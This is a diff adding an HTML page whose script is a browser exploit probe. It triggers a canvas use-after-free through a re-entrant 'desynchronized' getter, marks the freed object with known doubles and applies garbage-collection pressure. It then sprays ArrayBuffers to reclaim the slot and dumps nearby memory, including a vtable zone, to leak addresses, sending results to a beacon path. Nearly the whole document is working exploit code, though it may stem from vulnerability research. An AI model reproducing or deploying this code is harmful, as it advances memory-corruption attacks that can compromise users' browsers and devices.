@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4I desync UAF standalone header disclosure</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4I: p568v11 desync UAF standalone — AB 768 reclaim + header disclosure (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4I: f4h phase E STANDALONE (f4h died OOM in E after C+D canvas
+  accumulation; this probe runs E alone on a cold boot).
+
+  p568v11 trigger: desynchronized getter, canvas 300x150, appendChild.
+  f4h confirmed: inner != outer (UAF real) on 14.20 Pro.
+  Then: write known doubles through inner, strong GC pressure, spray
+  500 x 768B ABs raw, find ABs with the known doubles (= reclaimed state
+  slot), dump header region (8 doubles before first known double =
+  vtable/m_canvas/m_stateStack zone) = address disclosure attempt.
+
+  Beacons: image /beacon/F4I-<tag>?d=...
+  CRASH_CLASS: HIGH — run cold, one boot per attempt.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bk(tag, d) {
+  var msg = tag + (d !== undefined ? ' ' + String(d).slice(0, 800) : '');
+  say(msg);
+  try {
+    new Image().src = '/beacon/F4I-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(d === undefined ? '' : d).slice(0, 800));
+  } catch (e) {}
+}
+bk('START', navigator.userAgent.slice(0, 90));
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') +
+           ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch (e) { return 'ERR'; }
+}
+
+var tc = document.createElement('canvas');
+if (!tc.getContext('bitmaprenderer')) { bk('DEAD', 'no bmr'); throw new Error('no bmr'); }
+bk('P0', 'bmr OK');
+tc = null;
+
+/* p568v11 trigger */
+var inner = null;
+var cv = document.createElement('canvas');
+cv.width = 300; cv.height = 150;
+document.body.appendChild(cv);
+var opts = {};
+Object.defineProperty(opts, 'desynchronized', {
+  get: function () { inner = cv.getContext('2d'); return false; }
+});
+var outer = null;
+try { outer = cv.getContext('2d', opts); } catch (e) {}
+if (!inner) { bk('FAIL', 'no inner'); throw new Error('no inner'); }
+if (inner === outer) { bk('FAIL', 'inner===outer no UAF'); throw new Error('no uaf'); }
+bk('UAF-OK', 'inner!=outer desync trigger fired');
+
+/* known doubles through inner */
+var KE = [1618.0339, 2718.2818, 3141.5926, 1123.5813, 1324.6172];
+try {
+  inner.setTransform(KE[0], KE[1], KE[2], KE[3], KE[4], KE[0] + KE[1]);
+  inner.lineWidth = KE[2];
+  inner.miterLimit = KE[3];
+  inner.globalAlpha = KE[4] / 10000;
+  bk('MARKED', 'wrote ' + KE.join('/'));
+} catch (e) { bk('MARKED', 'ERR:' + e.message); }
+
+/* strong GC pressure before spray */
+var gcBufs = [];
+for (var i = 0; i < 200; i++) { try { gcBufs.push(new ArrayBuffer(1048576)); } catch (e) { break; } }
+gcBufs = null;
+bk('GC-PRESSURE', 'done');
+
+/* spray 500 x 768B ABs raw */
+var abs = [];
+for (var i = 0; i < 500; i++) abs.push(new ArrayBuffer(768));
+bk('AB-SPRAY', abs.length + ' x 768B raw');
+
+/* find ABs containing the known doubles */
+var hits = 0;
+var hitIdx = [];
+for (var i = 0; i < abs.length; i++) {
+  var view = new Float64Array(abs[i]);
+  for (var j = 0; j < view.length; j++) {
+    var found = false;
+    for (var k = 0; k < KE.length; k++) {
+      if (view[j] === KE[k]) { found = true; break; }
+    }
+    if (found) { hits++; hitIdx.push(i); break; }
+  }
+}
+bk('RESULT', hits + ' ABs contain known doubles');
+
+/* header dump for up to 3 hits */
+for (var h = 0; h < Math.min(hits, 3); h++) {
+  var i = hitIdx[h];
+  var view = new Float64Array(abs[i]);
+  var ko = -1;
+  for (var j = 0; j < view.length; j++) {
+    var found = false;
+    for (var k = 0; k < KE.length; k++) {
+      if (view[j] === KE[k]) { found = true; break; }
+    }
+    if (found) { ko = j; break; }
+  }
+  var start = Math.max(0, ko - 8);
+  var dump = [];
+  for (var k = start; k < Math.min(ko + 8, view.length); k++) dump.push('[' + k + ']=' + f64hex(view[k]));
+  bk('HEADER', 'AB[' + i + '] ko=' + ko + ' ' + dump.join(' '));
+}
+
+/* if no hits: any non-zero AB (zeroed-reclaim style) */
+if (hits === 0) {
+  var nz = 0;
+  for (var i = 0; i < abs.length; i++) {
+    var view = new Float64Array(abs[i]);
+    var allZero = true;
+    for (var j = 0; j < Math.min(view.length, 64); j++) {
+      if (view[j] !== 0) { allZero = false; break; }
+    }
+    if (!allZero) {
+      nz++;
+      if (nz <= 3) {
+        var dump = [];
+        for (var k = 0; k < 16; k++) dump.push(f64hex(view[k]));
+        bk('NONZERO', 'AB[' + i + '] ' + dump.join(' '));
+      }
+    }
+  }
+  bk('NZCOUNT', nz + ' ABs non-zero in first 64 doubles');
+}
+bk('DONE', 'all phases complete');
+</script>
+</body>
+</html>
